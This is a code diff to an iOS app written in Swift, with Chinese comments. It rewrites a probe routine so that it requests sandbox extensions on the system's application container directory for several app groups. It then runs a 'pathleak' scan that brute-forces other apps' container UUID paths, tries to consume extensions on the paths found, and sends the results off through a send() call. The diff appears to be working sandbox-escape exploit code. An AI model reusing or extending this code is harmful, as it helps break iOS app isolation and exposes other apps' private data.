@@ -204,25 +204,36 @@ struct ContentView: View {
     func probeAll() {
         let g = groupID()
         log("group: \(g)")
-        let targets = [
-            "/private/var/mobile/Containers/Data/Application",
-            "/private/var/mobile/Containers/Shared/AppGroup",
-            "/private/var/mobile/Containers/Data/InternalDaemon",
-            "/private/var/mobile/Containers/Data/PluginKitPlugin",
-            "/var/containers/Data/System"
-        ]
         var out: [[String: Any]] = []
-        for t in targets {
+
+        // 1) 逐个 group 试父目录
+        let groups = ["group.b24f70af26b12cfb.1","group.b24f70af26b12cfb.2","group.b24f70af26b12cfb.3","group.b24f70af26b12cfb.4","group.b24f70af26b12cfb.5"]
+        for gg in groups {
             for alt in [false, true] {
-                let h = worse_query(t, g, alt, false)
-                let d = errText()
-                log("\(alt ? "alt" : "std") \(h)  \(t)")
-                if !d.isEmpty { log("   \(d)") }
-                out.append(["target": t, "alt": alt, "handle": h, "detail": d])
+                let h = worse_query("/private/var/mobile/Containers/Data/Application", gg, alt, false)
+                log("parent \(gg.suffix(1)) alt=\(alt) -> \(h)")
+                out.append(["kind": "parent", "group": gg, "alt": alt, "handle": h, "detail": errText()])
                 if h > 0 { worse_query_release(h) }
             }
         }
-        send(["stage": "probe", "group": g, "results": out])
+
+        // 2) pathleak 扫 UUID
+        let base = "/private/var/mobile/Containers/Data/Application"
+        let found = pathleak(base, 300000) as? [String] ?? []
+        log("pathleak -> \(found.count) paths")
+        for p in found.prefix(8) { log("  \(p)") }
+        out.append(["kind": "pathleak", "count": found.count, "sample": Array(found.prefix(30))])
+
+        // 3) 对每个找到的 UUID 申请扩展
+        var ok = 0
+        for p in found.prefix(6) {
+            let h = worse_query(p, g, false, false)
+            log("consume \(p.suffix(20)) -> \(h)")
+            out.append(["kind": "consume", "path": p, "handle": h, "detail": errText()])
+            if h > 0 { worse_query_release(h); ok += 1 }
+        }
+        log("consume ok: \(ok)")
+        send(["stage": "probe2", "group": g, "results": out])
     }
 
     func indexApps() {
